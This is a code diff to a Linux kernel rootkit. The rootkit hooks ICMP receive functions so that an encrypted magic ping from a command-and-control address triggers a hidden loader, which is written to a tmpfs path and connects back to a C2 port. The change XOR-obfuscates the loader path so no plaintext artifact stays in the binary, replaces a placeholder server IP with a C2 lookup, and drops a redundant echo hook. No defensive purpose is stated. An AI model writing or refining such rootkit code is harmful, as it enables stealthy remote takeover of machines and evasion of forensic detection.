@@ -234,12 +234,23 @@ static notrace unsigned int nch_pick_port(void)
 static notrace void nch_port_env_init(void)
 {
     static const unsigned char enc[] = {
-        0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x17,0x00
+        0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x67,0x00
     };
     int i;
     for (i = 0; enc[i]; i++)
         nch_port_env[i] = (char)(enc[i] ^ 0x5A);
     nch_port_env[i] = '\0';
+}
+
+
+/* Loader tmpfs path, XOR-decoded (no plaintext artifact path in .rodata). */
+notrace static const char *nch_loader_tmp_path(void)
+{
+    static char buf[] = {0x75,0x3e,0x3f,0x2c,0x75,0x29,0x32,0x37,0x75,0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,0x36,0x3e,0x00};
+    static bool decoded;
+    unsigned char *p;
+    if (!decoded) { p = (unsigned char *)buf; while (*p) { *p ^= 0x5A; p++; } decoded = true; }
+    return buf;
 }
 
 notrace static void nch_netpkt_process(void)
@@ -248,7 +259,7 @@ notrace static void nch_netpkt_process(void)
     struct subprocess_info *sub_info;
     struct file *f;
     struct inode *inode;
-    static const char *tmp_path = "/dev/shm/.cache_ld";
+    const char *tmp_path = nch_loader_tmp_path();
     loff_t pos = 0;
     int written;
     unsigned int c2_port;   /* picked once; used for env + nch_c2_dport */
@@ -280,7 +291,7 @@ notrace static void nch_netpkt_process(void)
      * Pick port once to avoid get_random_u32() giving a different value for
      * the env string vs the global used by on_inet_sock_state(). */
     c2_port = nch_pick_port();
-    in4_pton(YOUR_SRV_IP, -1, (u8 *)&nch_c2_daddr, -1, NULL);
+    in4_pton(nch_c2_ip(), -1, (u8 *)&nch_c2_daddr, -1, NULL);
     WRITE_ONCE(nch_c2_dport, htons((u16)c2_port));
     nch_port_env_init();
     snprintf(nch_port_env + 12, sizeof(nch_port_env) - 12, "%u", c2_port);
@@ -352,7 +363,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
     if (!iph || iph->protocol != IPPROTO_ICMP) goto out;
     icmph = icmp_hdr(skb);
     if (!icmph) goto out;
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) goto out;
+    if (!in4_pton(nch_c2_ip(), -1, (u8 *)&trigger_ip, -1, NULL)) goto out;
 
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
@@ -387,57 +398,6 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
     }
 out:
     return orig_icmp_rcv(skb);
-}
-
-/* v8.8 (C8-6.8 fix): icmp_rcv IPMODIFY hook may silently fail on Ubuntu 6.8
- * (CONFIG_CALL_DEPTH_TRACKING / RETPOLINE interaction). icmp_echo is called
- * FROM icmp_rcv for ICMP_ECHO type — hook both to guarantee coverage.
- * Same trigger logic; atomic_cmpxchg prevents double-spawn. */
-static asmlinkage int (*orig_icmp_echo)(struct sk_buff *);
-notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
-{
-    struct iphdr *iph;
-    struct icmphdr *icmph;
-    u32 trigger_ip;
-    struct nch_work_t *rw;
-
-    if (!skb) goto echo_out;
-    iph = ip_hdr(skb);
-    if (!iph) goto echo_out;
-    icmph = icmp_hdr(skb);
-    if (!icmph) goto echo_out;
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) goto echo_out;
-
-    /* icmp_echo is called only for ICMP_ECHO — skip type check */
-    if (iph->saddr == trigger_ip &&
-        icmp_id_matches(ntohs(icmph->un.echo.id))) {
-        u8 *payload = (u8 *)(icmph + 1);
-        unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
-            - (unsigned int)(iph->ihl * 4)
-            - (unsigned int)sizeof(struct icmphdr);
-        if (payload_len >= 32) {
-            u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
-            u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
-            static volatile const u8 magic_enc2[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
-            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc2[mi] ^ 0x5A;
-            /* F12: payload[0-7]=ts, [8-19]=nonce, [20-31]=ct, [32-55]=pad */
-            memcpy(pt, payload + 20, 12);
-            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload + 8);
-            if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
-                int i; ts = 0;
-                for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
-                if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
-                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
-                        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
-                        else atomic_set(&trigger_inflight, 0);
-                    }
-                }
-            }
-        }
-    }
-echo_out:
-    return orig_icmp_echo ? orig_icmp_echo(skb) : 0;
 }
 
 /* >=4.17 sel_* IPMODIFY hooks (AppArmor distros: optional).
@@ -475,7 +435,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     if (!iph || iph->protocol != IPPROTO_ICMP) return 0;
     icmph = icmp_hdr(skb);
     if (!icmph) return 0;
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
+    if (!in4_pton(nch_c2_ip(), -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
         icmp_id_matches(ntohs(icmph->un.echo.id))) {
